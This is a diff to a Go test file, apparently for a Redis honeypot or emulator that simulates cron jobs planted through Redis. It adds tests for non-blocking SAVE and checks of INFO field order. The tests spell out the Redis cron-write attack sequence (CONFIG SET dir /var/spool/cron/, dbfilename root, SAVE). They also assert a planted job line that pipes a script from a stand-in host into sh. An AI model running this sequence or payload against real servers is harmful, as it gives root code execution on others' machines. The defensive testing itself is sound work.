@@ -29,6 +29,7 @@ type testBackend struct {
 	sources  map[string]string
 	dirs     map[string]bool
 	users    map[string]bool
+	block    chan struct{} // if set, Run waits for it to close
 	notes    []string
 	read     []string
 	upstream []string
@@ -69,6 +70,9 @@ func (b *testBackend) ReadFile(p string) ([]byte, error) {
 }
 
 func (b *testBackend) Run(origin, cmd string) string {
+	if b.block != nil {
+		<-b.block
+	}
 	b.locked(func() { b.runs = append(b.runs, origin+": "+cmd) })
 	if cmd == "id" {
 		return "uid=0(root) gid=0(root) groups=0(root)\n"
@@ -103,6 +107,21 @@ func (b *testBackend) waitUpstream(t *testing.T, n int) []string {
 		}
 	}
 	t.Fatalf("waited for %d replication outcomes; got %q", n, b.upstream)
+	return nil
+}
+
+// waitRuns waits for n commands to have run, as cron jobs run in the
+// background, and returns them.
+func (b *testBackend) waitRuns(t *testing.T, n int) []string {
+	t.Helper()
+	var got []string
+	for deadline := time.Now().Add(10 * time.Second); time.Now().Before(deadline); time.Sleep(5 * time.Millisecond) {
+		b.locked(func() { got = slices.Clone(b.runs) })
+		if len(got) >= n {
+			return got
+		}
+	}
+	t.Fatalf("waited for %d commands to run; got %q", n, got)
 	return nil
 }
 
@@ -215,8 +234,36 @@ func TestCronPlantRunsJob(t *testing.T) {
 	if !bytes.HasPrefix(saved, []byte("REDIS0009")) || !bytes.Contains(saved, []byte(job)) {
 		t.Errorf("saved table = %q", saved)
 	}
-	if len(b.runs) != 1 || b.runs[0] != "redis cron job for root: curl -fsSL http://198.51.100.8/r.sh | sh" {
-		t.Errorf("cron ran %q", b.runs)
+	if runs := b.waitRuns(t, 1); len(runs) != 1 || runs[0] != "redis cron job for root: curl -fsSL http://198.51.100.8/r.sh | sh" {
+		t.Errorf("cron ran %q", runs)
+	}
+}
+
+// TestSaveDoesNotWaitForCron checks that SAVE replies, and the server goes on
+// serving, while a planted job is still running.
+func TestSaveDoesNotWaitForCron(t *testing.T) {
+	b, send := newTest(t)
+	release := make(chan struct{})
+	b.block = release
+	for _, args := range [][]string{
+		{"SET", "x", "\n* * * * * sleep 60\n"},
+		{"CONFIG", "SET", "dir", "/var/spool/cron/"},
+		{"CONFIG", "SET", "dbfilename", "root"},
+		{"SAVE"},
+		{"CONFIG", "SET", "dbfilename", "dump.rdb"},
+	} {
+		if got := send(resp(args...)); !strings.HasPrefix(got, "+OK") {
+			t.Errorf("%q => %q, want +OK", args, got)
+		}
+	}
+	b.locked(func() {
+		if len(b.runs) != 0 {
+			t.Errorf("job finished before it was released: %q", b.runs)
+		}
+	})
+	close(release)
+	if runs := b.waitRuns(t, 1); runs[0] != "redis cron job for root: sleep 60" {
+		t.Errorf("cron ran %q", runs)
 	}
 }
 
@@ -748,7 +795,22 @@ func TestRedis62HaikuInfo(t *testing.T) {
 			kv[k] = v
 		}
 	}
+	// The order of redis 6.2.14's genRedisInfoString.
+	var order []string
+	server, _, _ := strings.Cut(strings.TrimPrefix(raw, "# Server\r\n"), "\r\n\r\n")
+	for line := range strings.SplitSeq(server, "\r\n") {
+		k, _, _ := strings.Cut(line, ":")
+		order = append(order, k)
+	}
+	if want := strings.Fields(`redis_version redis_git_sha1 redis_git_dirty redis_build_id redis_mode os arch_bits
+		monotonic_clock multiplexing_api atomicvar_api gcc_version process_id process_supervised run_id tcp_port
+		server_time_usec uptime_in_seconds uptime_in_days hz configured_hz lru_clock executable config_file
+		io_threads_active`); !slices.Equal(order, want) {
+		t.Errorf("Redis 6.2 INFO server fields = %q, want %q", order, want)
+	}
 	for field, want := range map[string]string{
+		"atomicvar_api":             "c11-builtin",
+		"monotonic_clock":           "POSIX clock_gettime",
 		"mem_allocator":             "libc",
 		"total_system_memory":       "8589934592",
 		"total_system_memory_human": "8.00G",
@@ -786,8 +848,8 @@ func TestSystemCrontabSkipsUnknownUsers(t *testing.T) {
 		t.Fatalf("SAVE = %q", got)
 	}
 
-	if !slices.Equal(b.runs, []string{"redis cron job for root: echo ok"}) {
-		t.Errorf("system crontab runs = %q, want only valid root job", b.runs)
+	if runs := b.waitRuns(t, 1); !slices.Equal(runs, []string{"redis cron job for root: echo ok"}) {
+		t.Errorf("system crontab runs = %q, want only valid root job", runs)
 	}
 }
 
